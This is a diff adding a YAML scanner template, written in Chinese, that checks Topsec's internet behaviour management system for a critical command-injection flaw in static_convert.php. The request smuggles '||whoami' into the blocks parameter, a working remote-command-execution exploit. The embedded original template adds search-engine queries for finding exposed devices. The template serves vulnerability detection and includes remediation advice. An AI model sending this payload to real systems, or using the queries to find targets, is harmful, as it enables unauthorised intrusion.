@@ -1,0 +1,76 @@
+Id:
+VulnIde: 'vuln-Tss-1104-2'
+Name: '天融信上网行为管理系统 /view/IPV6/naborTable/static_convert.php接口blocks参数存在任意命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/view/IPV6/naborTable/static_convert.php?blocks[0]=||whoami'
+    Headers: |-
+      max-redirects: 3
+      matchers-condition: and
+      matchers: 
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)(^|[^a-z0-9_:\\])(nt authority\\(?:system|local service|network service)|[a-z][a-z0-9_.-]{1,31}\\(?:administrator|admin|system|user|root|guest|www-data|nobody))( |$|[^a-z0-9_.\\-])'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】天融信上网行为管理系统 /view/IPV6/naborTable/static_convert.php接口blocks参数存在任意命令执行漏洞
+
+  id: Topsec_TopACM_static_convert_RCE
+
+  info:
+  name: Topsec_TopACM_static_convert_RCE
+  author: HK
+  severity: critical
+  description: 天融信上网行为管理系统 /view/IPV6/naborTable/static_convert.php接口blocks参数存在任意命令执行漏洞
+  metadata:
+  max-request: 1
+  Fofa-query: body="/images/arrow03.png" && body="400-7770777"
+  Quaker-query: body="/images/arrow03.png" && body="400-7770777"
+  Hunter-query: body="/images/arrow03.png" && body="400-7770777"
+  verified: true
+
+  http:
+  - raw:
+  - |+
+  @timeout: 30s
+  GET /view/IPV6/naborTable/static_convert.php?blocks[0]=||whoami HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+
+  max-redirects: 3
+  matchers-condition: and
+  matchers:
+  - type: word
+  part: body
+  words:
+  - whoami
+
+
+
+
+  Topsec_TopACM_static_convert_RCE.yaml
+  【判定依据】响应体出现 Windows `whoami` 的输出结构（`域\用户名`，如 `nt authority\system`、`xx\administrator`）——命令执行结果回显，是硬证据。
+  【已知边界】已用正则限定到真实账户名格式；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-18411）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
